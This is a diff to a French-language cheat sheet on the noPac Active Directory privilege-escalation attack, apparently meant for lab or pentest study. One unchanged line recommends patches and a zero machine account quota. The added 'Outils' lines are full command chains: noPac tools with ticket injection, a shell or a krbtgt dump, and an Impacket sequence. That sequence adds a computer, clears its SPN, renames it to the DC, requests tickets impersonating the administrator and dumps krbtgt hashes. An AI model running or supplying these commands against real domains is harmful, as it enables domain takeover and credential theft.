@@ -54,5 +54,7 @@ sections:
       - "**Parade** : correctifs de novembre 2021, et `MAQ` à zéro sur les OU utilisateur."
   - titre: Outils
     points:
-      - "`noPac.exe scan -domain domaine.local -user user -pass mdp` puis `noPac.exe exploit -domain ... -dc ...`."
-      - "Alternatives : `Impacket` en deux étapes (rename puis U2U), ou `MiniNoPac`."
+
+      - "`noPac.exe scan -domain domaine.lab -user utilisateur -pass motdepasse` puis `noPac.exe -domain domaine.lab -user utilisateur -pass motdepasse -dc dc01.domaine.lab -mAccount pc01 -mPassword 'MotDePasse1!' /service cifs /ptt` (cube0x0/noPac, C#) ; variante Python : `python noPac.py domaine.lab/utilisateur:motdepasse -dc-ip 10.0.0.10 --impersonate administrateur -shell` ou `-dump -just-dc-user domaine.lab/krbtgt` (Ridter/noPac)."
+      - "Variante Impacket (TheHackerRecipes) : `addcomputer.py -computer-name 'PC01$' -computer-pass 'MotDePasse1!' domaine.lab/utilisateur:motdepasse`, `addspn.py --clear -t 'PC01$' -u 'DOMAINE\\utilisateur' -p motdepasse dc01.domaine.lab`, `renameMachine.py -current-name 'PC01$' -new-name 'DC01' -dc-ip 10.0.0.10 domaine.lab/utilisateur:motdepasse` — `renameMachine.py` et `addspn.py` viennent de la PR Impacket #1224, non fusionnée."
+      - "`getTGT.py -dc-ip 10.0.0.10 domaine.lab/DC01:'MotDePasse1!'`, renommer en retour (`renameMachine.py -current-name 'DC01' -new-name 'PC01$'`), puis `KRB5CCNAME=DC01.ccache getST.py -self -impersonate administrateur -altservice cifs/DC01 -k -no-pass -dc-ip 10.0.0.10 domaine.lab/DC01` et `KRB5CCNAME=administrateur.ccache secretsdump.py -just-dc-user krbtgt -k -no-pass -dc-ip 10.0.0.10 dc01.domaine.lab`."
